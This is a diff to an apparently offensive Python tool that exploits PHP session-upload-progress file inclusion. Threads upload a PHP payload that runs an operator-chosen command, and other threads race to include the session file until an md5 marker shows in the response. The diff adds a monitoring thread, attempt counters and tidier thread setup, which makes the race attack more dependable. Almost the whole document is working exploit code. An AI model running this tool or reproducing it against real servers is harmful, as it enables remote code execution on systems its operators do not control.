@@ -1,5 +1,6 @@
 import argparse
 import threading
+import time
 import tomllib
 from copy import copy
 from datetime import datetime
@@ -32,6 +33,7 @@ log = exp.log.get_logger()
 
 config: SessincConfig = None  # type: ignore
 event = threading.Event()
+upload_count = include_count = 0
 
 
 def get_args() -> argparse.Namespace:
@@ -60,13 +62,11 @@ def get_args() -> argparse.Namespace:
     return parser.parse_args()
 
 
-def upload(
-    target: str,
-    file: UploadFile,
-    keyword: str,
-):
+def upload(target: str, file: UploadFile, keyword: str) -> None:
     """文件上传线程"""
-    payload = f"<?php echo md5({keyword});{config.session.command} ?>"
+    global upload_count
+
+    payload = f"<?php echo md5('{keyword}');{config.session.command} ?>"
 
     while event.is_set():
         try:
@@ -75,6 +75,7 @@ def upload(
                 data={"PHP_SESSION_UPLOAD_PROGRESS": payload},
                 files={"file": file.to_tuple()},
             )
+            upload_count += 1
         except Timeout:
             log.warn(f"{target} - timeout (upload)")
             event.clear()
@@ -85,13 +86,10 @@ def upload(
             reporter.error.add(target)
 
 
-def include(
-    target: str,
-    keyword: str,
-    request_config: SessincConfig.Request,
-):
+def include(target: str, keyword: str, request_config: SessincConfig.Request) -> None:
     """文件包含线程"""
-    # TODO: 限制最大次数
+    global include_count
+
     keyword = exp.crypto.md5(keyword)
 
     while event.is_set():
@@ -104,12 +102,14 @@ def include(
                 cookies=request_config.cookies,
                 data=request_config.data,
             )
-            log.debug(f"include response <{resp.status_code}>:\n{resp.text}")
+
             if keyword in resp.text and event.is_set():
                 event.clear()
                 log.ok("session 文件包含成功")
                 log.info(f"返回内容:\n{resp.text}")
                 reporter.success.add(target)
+
+            include_count += 1
         except Timeout:
             log.warn(f"{target} - timeout (include)")
             event.clear()
@@ -120,7 +120,53 @@ def include(
             reporter.error.add(target)
 
 
-def attack(target: URL):
+def monitor(target: str) -> None:
+    """
+    监控线程
+
+    负责监控上传和包含的 次数/速率, 在 次数过多/速率过慢 时及时停止任务
+    """
+    pre_upload_count = pre_include_count = 0
+
+    while event.is_set():
+        for _ in range(5):
+            if not event.is_set():
+                break
+            time.sleep(1)
+
+        upload_speed = (upload_count - pre_upload_count) / 5
+        include_speed = (include_count - pre_include_count) / 5
+        pre_upload_count = upload_count
+        pre_include_count = include_count
+
+        log.info(
+            f"已完成上传: {upload_count} 次, 速率: {upload_speed:.1f}/s; "
+            f"已尝试包含: {include_count} 次, 速率: {include_speed:.1f}/s"
+        )
+
+        if (
+            upload_speed < config.upload.lowest_speed
+            or include_speed < config.include.lowest_speed
+        ) and event.is_set():
+            event.clear()
+            log.warn(f"{target} - 上传或包含速率过慢, 放弃任务")
+            reporter.slow.add(target)
+            break
+
+        if (
+            config.include.max_try >= 0
+            and include_count > config.include.max_try
+            and event.is_set()
+        ):
+            event.clear()
+            log.warn(f"{target} - maximum number of attempts exceeded, ending mission")
+            reporter.timeout.add(target)
+            break
+
+
+def attack(target: URL) -> None:
+    global upload_count, include_count
+
     log.info(f"start attack: {target}")
 
     sessid = exp.rand.rand_word(26)
@@ -145,39 +191,33 @@ def attack(target: URL):
         case "data":
             request_config.data[vuln_arg] = include_path
 
-    keyword = exp.rand.rand_digits(3)
+    keyword = exp.rand.rand_word(3)
+    log.debug(f"{keyword=}, md5(keyword)={exp.crypto.md5(keyword)}")
     upload_file = UploadFile(
         name=f"{exp.rand.rand_word(3)}",
         content=b"a" * 1024 * config.upload.size,
         type=ContentType.plain,
     )
+    upload_count = include_count = 0
 
-    # 创建文件包含线程
-    include_threads = exp.mt.create_threads(
-        include,
-        kwargs={
-            "target": target.url,
-            "keyword": keyword,
-            "request_config": request_config,
-        },
-        n=config.include.threads,
-    )
     # 创建文件上传线程
     upload_threads = exp.mt.create_threads(
-        upload,
-        kwargs={
-            "target": target.root.url,
-            "file": upload_file,
-            "keyword": keyword,
-        },
-        n=config.upload.threads,
+        upload, (target.root.url, upload_file, keyword), n=config.upload.threads
     )
+    # 创建文件包含线程
+    include_threads = exp.mt.create_threads(
+        include, (target.url, keyword, request_config), n=config.include.threads
+    )
+    # 创建监控线程
+    monitor_threads = exp.mt.create_threads(monitor, (target.url,), n=1)
     # 启动线程并等待结束
     event.set()
-    (include_threads + upload_threads).run().join()
+    (upload_threads + include_threads + monitor_threads).run().join()
 
 
 def main() -> None:
+    global config
+
     args = get_args()
     exp.misc.show_banner(banner)
 
@@ -198,7 +238,6 @@ def main() -> None:
         _config["vuln"]["field"] = args.vuln_field
     if args.command:
         _config["session"]["command"] = args.command
-    log.debug(f"{_config=}")
 
     config = load_config(_config)
     log.debug(f"{config=}")
